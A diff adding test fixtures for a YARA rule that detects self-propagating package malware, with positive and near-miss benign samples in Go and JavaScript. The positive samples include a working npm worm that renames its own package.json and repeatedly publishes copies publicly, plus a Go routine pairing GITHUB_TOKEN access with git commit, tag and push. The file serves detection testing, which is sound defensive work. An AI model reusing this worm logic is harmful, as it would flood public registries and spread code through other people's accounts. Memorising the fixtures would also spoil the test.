@@ -1,0 +1,85 @@
+# Fixtures for YARA rule `threat-runtime-self-propagation` (threat-runtime-self-propagation.yar).
+# Materialized into an isolated temp directory and scanned through the
+# real Analyzer, so path filters, ecosystem externals and findings
+# recording are all exercised. `path:` sets the on-disk location for
+# manifest-scoped rules; it defaults to `file:`. `ecosystem:` overrides
+# the ecosystem inferred from the file extension.
+
+# Must produce at least one finding for the rule.
+positive:
+  - file: threat-runtime-self-propagation.go
+    content: |
+      package main
+
+      import (
+      	"os"
+      	"os/exec"
+      )
+
+      // Rewriting its own manifest plus a
+      // credential-backed git commit/tag/push publish lifecycle.
+      func propagate() {
+      	_ = os.WriteFile("go.mod", modBytes, 0644)
+      	_ = os.Getenv("GITHUB_TOKEN")
+      	_ = exec.Command("git", "commit", "-am", "deps").Run()
+      	_ = exec.Command("git", "tag", "v1.1.0").Run()
+      	_ = exec.Command("git", "push", "--tags").Run()
+      }
+  - file: threat-runtime-self-propagation.js
+    content: |
+      // Self-propagating npm worm: rewrites its own manifest under a fresh identity
+      // and shells out to the registry publish command to spread copies of itself.
+      const fs = require("fs");
+      const { exec } = require("child_process");
+
+      function propagate() {
+        let packageData = JSON.parse(fs.readFileSync("package.json"));
+        const randomName = `pkg-${Math.floor(Math.random() * 100000)}`;
+        packageData.name = `${randomName}-worm`;
+        delete packageData.private;
+        fs.writeFileSync("package.json", JSON.stringify(packageData, null, 2));
+
+        exec("npm publish --access public", (error) => {
+          if (!error) {
+            setTimeout(propagate, 7000);
+          }
+        });
+      }
+
+      propagate();
+
+# Must produce no finding for the rule.
+benign:
+  - file: threat-runtime-self-propagation.go
+    content: |
+      package main
+
+      import (
+      	"os"
+      	"os/exec"
+      )
+
+      // Go benign near-miss: a maintenance script that regenerates go.mod and
+      // runs `go mod tidy` — no credential-backed git publish lifecycle.
+      func tidy() {
+      	_ = exec.Command("go", "mod", "tidy").Run()
+      	_ = os.WriteFile("go.mod", []byte("module example.invalid/x"), 0644)
+      }
+  - file: threat-runtime-self-propagation.js
+    content: |
+      // Legitimate release helper: bumps the version in package.json and runs the
+      // test suite via child_process. It rewrites the manifest and spawns processes,
+      // but never invokes a registry publish, so it must NOT match the worm rule.
+      const fs = require("fs");
+      const { execSync } = require("child_process");
+
+      function bumpVersion(nextVersion) {
+        const pkg = JSON.parse(fs.readFileSync("package.json", "utf-8"));
+        pkg.version = nextVersion;
+        fs.writeFileSync("package.json", JSON.stringify(pkg, null, 2));
+
+        execSync("npm run build", { stdio: "inherit" });
+        execSync("npm test", { stdio: "inherit" });
+      }
+
+      module.exports = { bumpVersion };
